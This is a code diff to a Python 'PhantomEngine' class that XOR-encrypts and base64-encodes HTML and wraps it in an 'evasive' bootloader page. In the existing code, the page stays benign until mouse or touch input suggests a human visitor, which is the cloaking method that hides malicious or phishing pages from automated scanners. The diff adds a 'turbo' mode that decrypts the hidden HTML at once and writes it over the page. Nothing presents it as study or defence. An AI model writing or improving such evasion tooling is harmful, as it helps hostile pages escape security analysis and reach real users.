@@ -52,11 +52,15 @@ class PhantomEngine:
         encoded = self._xor_cipher(html)
         return base64.b64encode(encoded.encode()).decode()
 
-    def generate_bootloader(self, encoded_data: str) -> str:
+    def generate_bootloader(self, encoded_data: str, render_turbo: bool = False) -> str:
         """
         Generates the evasive JIT (Just-In-Time) bootloader.
-        This page stays benign until human interaction/environment verification pass.
+        Turbo Mode: Renders instantly after basic integrity check.
+        Normal Mode: Waits for interaction.
         """
+        if render_turbo:
+            return self._generate_turbo_bootloader(encoded_data)
+            
         return f"""
 <!DOCTYPE html>
 <html>
@@ -125,6 +129,42 @@ class PhantomEngine:
 
         window.addEventListener('mousemove', checkHuman, {{ once: true }});
         window.addEventListener('touchstart', checkHuman, {{ once: true }});
+    }})();
+    </script>
+</body>
+</html>
+"""
+
+    def _generate_turbo_bootloader(self, encoded_data: str) -> str:
+        """High-performance, instant-rendering bootloader."""
+        return f"""
+<!DOCTYPE html>
+<html>
+<head>
+    <title>DissectX APEX_TURBO</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {{ background: #000; margin: 0; overflow: hidden; }}
+        #px-shell {{ width: 100vw; height: 100vh; background: #000; }}
+    </style>
+</head>
+<body>
+    <div id="px-shell"></div>
+    <script>
+    (function() {{
+        const k = "{self.xor_key}";
+        const p = "{encoded_data}";
+        
+        // Instant Decrypt (Async to avoid UI block)
+        requestAnimationFrame(() => {{
+            try {{
+                const d = atob(p);
+                const h = Array.from(d).map((c, i) => String.fromCharCode(c.charCodeAt(0) ^ k.charCodeAt(i % k.length))).join('');
+                document.open();
+                document.write(h);
+                document.close();
+            }} catch (e) {{ console.error("TURBO_BOOT_FAIL", e); }}
+        }});
     }})();
     </script>
 </body>
